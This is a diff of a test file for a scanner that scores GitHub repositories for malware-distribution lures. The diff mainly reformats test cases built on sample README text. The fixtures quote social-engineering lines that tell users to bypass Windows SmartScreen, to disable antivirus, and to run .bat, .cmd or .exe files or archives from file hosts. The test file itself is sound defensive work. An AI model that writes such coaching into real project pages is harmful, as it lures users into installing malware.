+        ownerType: "Organization",
+        name: "koboldcpp",
+        stars: 12_500,
+        forks: 842,
+        watchers: 109,
+        openIssues: 564,
+      },
     );
     expect(rulesOf(establishedFunnel)).toContain("README_ARCHIVE_LURE");
     expect(verdictOf(establishedFunnel)).toBe("high");
@@ -544,11 +805,14 @@ describe("hardening rules & evasion fixes", () => {
       watchers: 109,
       openIssues: 564,
     };
-    const docs = Array.from({ length: 20 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(" ");
+    const docs = Array.from({ length: 20 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(
+      " ",
+    );
 
     // 1. Throwaway + absolute /blob/ .bat (no raw param) + coaching → critical.
     const throwawayAbsBat = data({
-      readme: "Get https://github.com/someone/tool/blob/main/install.bat. Click More info, then Run anyway.",
+      readme:
+        "Get https://github.com/someone/tool/blob/main/install.bat. Click More info, then Run anyway.",
     });
     expect(rulesOf(throwawayAbsBat)).toContain("README_ARCHIVE_LURE");
     expect(verdictOf(throwawayAbsBat)).toBe("high");
@@ -561,7 +825,10 @@ describe("hardening rules & evasion fixes", () => {
     expect(verdictOf(throwawayRelBat)).toBe("high");
 
     // 3. Throwaway + /blob/ .cmd (absolute & relative) + coaching → critical.
-    for (const link of ["https://github.com/someone/tool/blob/main/setup.cmd", "[setup.cmd](setup.cmd)"]) {
+    for (const link of [
+      "https://github.com/someone/tool/blob/main/setup.cmd",
+      "[setup.cmd](setup.cmd)",
+    ]) {
       const throwawayCmd = data({ readme: `Run ${link}. Click More info, then Run anyway.` });
       expect(rulesOf(throwawayCmd)).toContain("README_ARCHIVE_LURE");
       expect(verdictOf(throwawayCmd)).toBe("high");
@@ -569,7 +836,10 @@ describe("hardening rules & evasion fixes", () => {
 
     // 4. Established + organic repo + relative make_pyinstaller.bat + mild FAQ → filtered out cleanly.
     const legitBuildScript = data(
-      { owner: established, readme: `${docs} Build with [make_pyinstaller.bat](make_pyinstaller.bat). On macOS, whitelist it in security settings.` },
+      {
+        owner: established,
+        readme: `${docs} Build with [make_pyinstaller.bat](make_pyinstaller.bat). On macOS, whitelist it in security settings.`,
+      },
       establishedMeta,
     );
     expect(rulesOf(legitBuildScript)).not.toContain("README_ARCHIVE_LURE");
@@ -579,7 +849,10 @@ describe("hardening rules & evasion fixes", () => {
     // 5. Established + /blob/ .bat?raw=true (or ?raw=1) + hard coaching → NOT exempted, stays critical.
     for (const rawParam of ["raw=true", "raw=1"]) {
       const establishedRawBat = data(
-        { owner: established, readme: `${docs} https://github.com/LostRuins/koboldcpp/blob/main/install.bat?${rawParam}. Disable your antivirus before running.` },
+        {
+          owner: established,
+          readme: `${docs} https://github.com/LostRuins/koboldcpp/blob/main/install.bat?${rawParam}. Disable your antivirus before running.`,
+        },
         establishedMeta,
       );
       expect(rulesOf(establishedRawBat)).toContain("README_ARCHIVE_LURE");
@@ -592,7 +865,10 @@ describe("hardening rules & evasion fixes", () => {
       "https://raw.githubusercontent.com/LostRuins/koboldcpp/main/blob/install.bat",
     ]) {
       const spoofedDir = data(
-        { owner: established, readme: `${docs} ${fakeBlob}. Disable your antivirus before running.` },
+        {
+          owner: established,
+          readme: `${docs} ${fakeBlob}. Disable your antivirus before running.`,
+        },
         establishedMeta,
       );
       expect(rulesOf(spoofedDir)).toContain("README_ARCHIVE_LURE");
@@ -600,7 +876,10 @@ describe("hardening rules & evasion fixes", () => {
 
     // 6. Established + /blob/ .exe + hard coaching → NOT exempted, stays critical.
     const establishedBlobExe = data(
-      { owner: established, readme: `${docs} https://github.com/LostRuins/koboldcpp/blob/main/app.exe. Disable your antivirus before running.` },
+      {
+        owner: established,
+        readme: `${docs} https://github.com/LostRuins/koboldcpp/blob/main/app.exe. Disable your antivirus before running.`,
+      },
       establishedMeta,
     );
     expect(rulesOf(establishedBlobExe)).toContain("README_ARCHIVE_LURE");
@@ -609,12 +888,18 @@ describe("hardening rules & evasion fixes", () => {
     // 7. Established + another repo's /blob/ .bat → NOT exempted (other-github is never trust-exempted).
     const otherBlobBat = "https://github.com/other/repo/blob/main/install.bat";
     const establishedOtherSingle = data(
-      { owner: established, readme: `${docs} [script](${otherBlobBat}). Disable your antivirus before running.` },
+      {
+        owner: established,
+        readme: `${docs} [script](${otherBlobBat}). Disable your antivirus before running.`,
+      },
       establishedMeta,
     );
     expect(rulesOf(establishedOtherSingle)).toContain("ARCHIVE_DOWNLOAD_LINK");
     const establishedOtherFunnel = data(
-      { owner: established, readme: `[Download](${otherBlobBat}) [Mirror](${otherBlobBat}). Disable your antivirus before running.` },
+      {
+        owner: established,
+        readme: `[Download](${otherBlobBat}) [Mirror](${otherBlobBat}). Disable your antivirus before running.`,
+      },
       establishedMeta,
     );
     expect(rulesOf(establishedOtherFunnel)).toContain("README_ARCHIVE_LURE");
@@ -631,14 +916,21 @@ describe("hardening rules & evasion fixes", () => {
     expect(rulesOf(data({ readme: legacyMega }))).toContain("FILEHOST_DOWNLOAD_LINK");
 
     // Two optional mirror file links inside a 20-link README stay at moderate weight (20), not strong funnel weight (35).
-    const docs = Array.from({ length: 18 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(" ");
+    const docs = Array.from({ length: 18 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(
+      " ",
+    );
     const mirrors = `${docs} [Mirror 1](https://www.mediafire.com/file/abc/app) [Mirror 2](https://mega.nz/file/xyz)`;
-    const mirrorEv = runRules(data({ readme: mirrors }), NOW).find((e) => e.ruleId === "FILEHOST_DOWNLOAD_LINK");
+    const mirrorEv = runRules(data({ readme: mirrors }), NOW).find(
+      (e) => e.ruleId === "FILEHOST_DOWNLOAD_LINK",
+    );
     expect(mirrorEv?.weight).toBe(20);
 
     // High-share filehost funnel stays strong (35).
-    const funnel = "[Download](https://www.mediafire.com/file/abc/app) [Mirror](https://mega.nz/file/xyz)";
-    const funnelEv = runRules(data({ readme: funnel }), NOW).find((e) => e.ruleId === "FILEHOST_DOWNLOAD_LINK");
+    const funnel =
+      "[Download](https://www.mediafire.com/file/abc/app) [Mirror](https://mega.nz/file/xyz)";
+    const funnelEv = runRules(data({ readme: funnel }), NOW).find(
+      (e) => e.ruleId === "FILEHOST_DOWNLOAD_LINK",
+    );
     expect(funnelEv?.weight).toBe(35);
   });
 
@@ -671,7 +963,9 @@ describe("hardening rules & evasion fixes", () => {
 
     // Pre-transfer owner CI artifacts (nightly.link) and sibling repos are also treated as self-owned,
     // while unrelated third-party nightly.link artifacts remain suspicious.
-    const docs = Array.from({ length: 20 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(" ");
+    const docs = Array.from({ length: 20 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(
+      " ",
+    );
     const oldOwnerNightly = data(
       {
         ref: { owner: "old-owner", repo: "app" },
@@ -705,11 +999,14 @@ describe("hardening rules & evasion fixes", () => {
       {
         ref: { owner: "old-owner", repo: "app" },
         owner: establishedOrg,
-        readme: "[Installer](https://github.com/old-owner/app-installer/releases) [Latest](https://github.com/old-owner/app-installer/releases/latest)",
+        readme:
+          "[Installer](https://github.com/old-owner/app-installer/releases) [Latest](https://github.com/old-owner/app-installer/releases/latest)",
       },
       { fullName: "new-org/app", owner: "new-org", ownerType: "Organization", name: "app" },
     );
-    const siblingEv = runRules(oldOwnerSibling, NOW).find((e) => e.ruleId === "README_REDIRECTS_TO_OTHER_REPO");
+    const siblingEv = runRules(oldOwnerSibling, NOW).find(
+      (e) => e.ruleId === "README_REDIRECTS_TO_OTHER_REPO",
+    );
     expect(siblingEv?.weight).toBe(10);
   });
 
@@ -743,7 +1040,9 @@ describe("RuleContext memoization", () => {
         readme: `Download ${zip}. If Windows protected your PC appears, click More info, then Run anyway.`,
       });
       const decisiveIds = runRules(decisive, NOW).map((e) => e.ruleId);
-      expect(decisiveIds).toEqual(expect.arrayContaining(["README_ARCHIVE_LURE", "BYPASS_WARNINGS_COACHING"]));
+      expect(decisiveIds).toEqual(
+        expect.arrayContaining(["README_ARCHIVE_LURE", "BYPASS_WARNINGS_COACHING"]),
+      );
       expect(decisiveIds).not.toContain("ARCHIVE_DOWNLOAD_LINK");
       expect(spy).toHaveBeenCalledTimes(1);
 
